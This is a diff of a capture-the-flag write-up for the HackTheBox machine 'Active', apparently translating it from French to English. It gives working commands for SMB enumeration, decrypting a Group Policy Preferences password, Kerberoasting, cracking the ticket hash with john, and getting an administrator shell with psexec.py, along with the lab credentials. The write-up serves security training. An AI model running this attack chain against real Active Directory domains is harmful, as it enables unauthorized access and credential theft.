@@ -37,20 +37,20 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2089).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2090).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**\
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Open Port Discovery with Nmap:**\
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.100 -oG allPorts
@@ -58,13 +58,13 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.100 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2091).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :**\
-Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:**\
+Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2092).png" alt=""><figcaption></figcaption></figure></div>
 
-**Scan de la version des ports avec Nmap :**\
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Port Version Scan with Nmap :**\
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p53,88,135,139,389,445,464,593,636,3268,3269,5722,9389,47001,49152,49153,49154,49155,49157,49158,49165,49168,49173 10.10.10.100 -oN targeted
@@ -76,7 +76,7 @@ nmap -sCV -p53,88,135,139,389,445,464,593,636,3268,3269,5722,9389,47001,49152,49
 
 ### **Enumeration SMB:**
 
-Utiliser crackmapexec pour énumérer les systèmes et trouver le nom de domaine.
+Use crackmapexec to list systems and find the domain name.
 
 ```bash
 crackmapexec smb 10.10.10.100
@@ -84,9 +84,9 @@ crackmapexec smb 10.10.10.100
 
 <figure><img src="../../../.gitbook/assets/image (1643).png" alt=""><figcaption></figcaption></figure>
 
-#### **Réglage de l'Heure avec NTP:**
+#### **Time adjustment with NTP:**
 
-Ajuster l'heure de la machine cible pour eviter des problèmes
+Adjust the target machine time to avoid problems
 
 ```bash
 ntpdate 10.10.10.100
@@ -96,13 +96,13 @@ ntpdate 10.10.10.100
 
 #### Configuration /etc/hosts:
 
-Ajout du Contrôleur de Domaine au fichier hosts pour permettre le ping :
+Added Domain Controller to hosts file to allow ping:
 
 <figure><img src="../../../.gitbook/assets/image (1644).png" alt=""><figcaption></figcaption></figure>
 
-### **Lister les Ressources Partagées**
+### **Listing Shared Resources**
 
-Utiliser smbclient ou smbmap pour explorer les ressources partagées sur le réseau.
+Use smbclient or smbmap to explore shared resources on the network.
 
 ```bash
 smbclient -L 10.10.10.100 -N
@@ -116,9 +116,9 @@ smbmap -H 10.10.10.100
 
 <figure><img src="../../../.gitbook/assets/image (1646).png" alt=""><figcaption></figcaption></figure>
 
-### **Recherche de Fichiers Spécifiques**:
+### **Search for Specific Files**:
 
-Explorer les répertoires à la recherche de fichiers pertinents
+Explore directories looking for relevant files
 
 ```bash
 smbmap -H 10.10.10.100 -r Replication
@@ -132,7 +132,7 @@ smbmap -H 10.10.10.100 -r Replication/active.htb
 
 <figure><img src="../../../.gitbook/assets/image (1648).png" alt=""><figcaption></figcaption></figure>
 
-On identifie le fichier `groups.xml` qui peut contenir des informations confidentielles.
+The `groups.xml` file is identified which may contain confidential information.
 
 ```bash
 smbmap -H 10.10.10.100 --download Replication/active.htb/Policies/{31B2F340-016D-11D2-945F-00C04FB984F9}/MACHINE/Preferences/Groups/Groups.xml
@@ -142,9 +142,9 @@ smbmap -H 10.10.10.100 --download Replication/active.htb/Policies/{31B2F340-016D
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1650).png" alt=""><figcaption></figcaption></figure></div>
 
-### **Décryptage de Mot de Passe:**
+### **Password decryption:**
 
-Utiliser `gpp-decrypt` pour décrypter les mots de passe stockés.
+Use `gpp-decrypt` to decrypt stored passwords.
 
 ```bash
 gpp-decrypt 'edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuNH8pG5aSVYdYw/NglVmQ'
@@ -152,9 +152,9 @@ gpp-decrypt 'edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh+ZGMeXOsQbCpZ3xUjTLfCuN
 
 <figure><img src="../../../.gitbook/assets/image (1651).png" alt=""><figcaption></figcaption></figure>
 
-### **Validation des Identifiants:**
+### **Identifier validation:**
 
-Utiliser crackmapexec pour vérifier si les identifiants sont valides
+Use crackmapexec to check if IDs are valid
 
 ```bash
 crackmapexec smb 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18'
@@ -162,9 +162,9 @@ crackmapexec smb 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18'
 
 <figure><img src="../../../.gitbook/assets/image (1652).png" alt=""><figcaption></figcaption></figure>
 
-### **Exploration des Permissions:**
+### **Exploration of Permissions:**
 
-Utiliser crackmapexec et smbmap pour explorer les permissions sur les partages réseau.
+Use crackmapexec and smbmap to explore permissions on network sharing.
 
 ```bash
 crackmapexec smb 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18' --shares
@@ -182,9 +182,9 @@ smbmap -H 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18' -r Users
 
 <figure><img src="../../../.gitbook/assets/image (1657).png" alt=""><figcaption></figcaption></figure>
 
-### **Connexion au Contrôleur de Domaine:**
+### **Login to the Domain Controller:**
 
-Utilisation de rpcclient pour se connecter au Contrôleur de Domaine et explorer les utilisateurs et les groupes :
+Using rpcclient to connect to the Domain Controller and explore users and groups:
 
 ```bash
 rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100
@@ -198,7 +198,7 @@ rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100
 rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'querygroupmem 0x200'
 ```
 
-#### - Pour obtenir les utilisateurs dans un groupe spécifique :
+#### - To get users in a specific group:
 
 ```bash
 rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'queryuser 0x1f4'
@@ -206,7 +206,7 @@ rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'queryuser 0x1
 
 <figure><img src="../../../.gitbook/assets/image (2096).png" alt=""><figcaption></figcaption></figure>
 
-#### - Pour énumérer les descriptions de tous les utilisateurs :
+#### - To list the descriptions of all users:
 
 ```bash
 rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'querydispinfo'
@@ -216,15 +216,15 @@ rpcclient -U "SVC_TGS%GPPstillStandingStrong2k18" 10.10.10.100 -c 'querydispinfo
 
 ## Vulnerability [Kerberoast](https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/kerberoast):
 
-La vulnérabilité Kerberoast est exploitée avec succès via la commande suivante :
+Kerberoast vulnerability is successfully exploited through the following command:
 
 ```bash
 GetUserSPNs.py active.htb/SVC_TGS:GPPstillStandingStrong2k18
 ```
 
-Cette commande permet de récupérer un ticket de service Grant-Ticketing Service (TGS) exploitant la vulnérabilité.
+This command recovers a Grant-Ticketing Service (TGS) service ticket that exploits the vulnerability.
 
-Ensuite, pour obtenir un hash administrateur, le paramètre -request est ajouté à la commande:
+Then, to get an administrator hash, the -request parameter is added to the command:
 
 ```bash
 GetUserSPNs.py active.htb/SVC_TGS:GPPstillStandingStrong2k18 -request
@@ -244,9 +244,9 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../../.gitbook/assets/image (2102).png" alt=""><figcaption></figcaption></figure>
 
-### **Validation des Identifiants:**
+### **Identifier validation:**
 
-Utiliser crackmapexec pour valider les identifiants obtenus
+Use crackmapexec to validate the credentials obtained
 
 ```bash
 crackmapexec smb 10.10.10.100 -u 'Administrator' -p 'Ticketmaster1968'
@@ -254,7 +254,7 @@ crackmapexec smb 10.10.10.100 -u 'Administrator' -p 'Ticketmaster1968'
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2103).png" alt=""><figcaption></figcaption></figure></div>
 
-### **Exécution du Psexec:**
+### **Psexec execution:**
 
 Utiliser psexec.py pour obtenir un shell interactif en tant qu'administrateur.
 
@@ -266,7 +266,7 @@ psexec.py active.htb/Administrator:Ticketmaster1968@10.10.10.100 cmd.exe
 
 ### **Obtention de la Flag Finale:**
 
-Réussir à obtenir la flag finale une fois l'accès administrateur est acquis.
+Successfully getting the final flag once the administrator access is acquired.
 
 <figure><img src="../../../.gitbook/assets/image (2105).png" alt=""><figcaption></figcaption></figure>
 
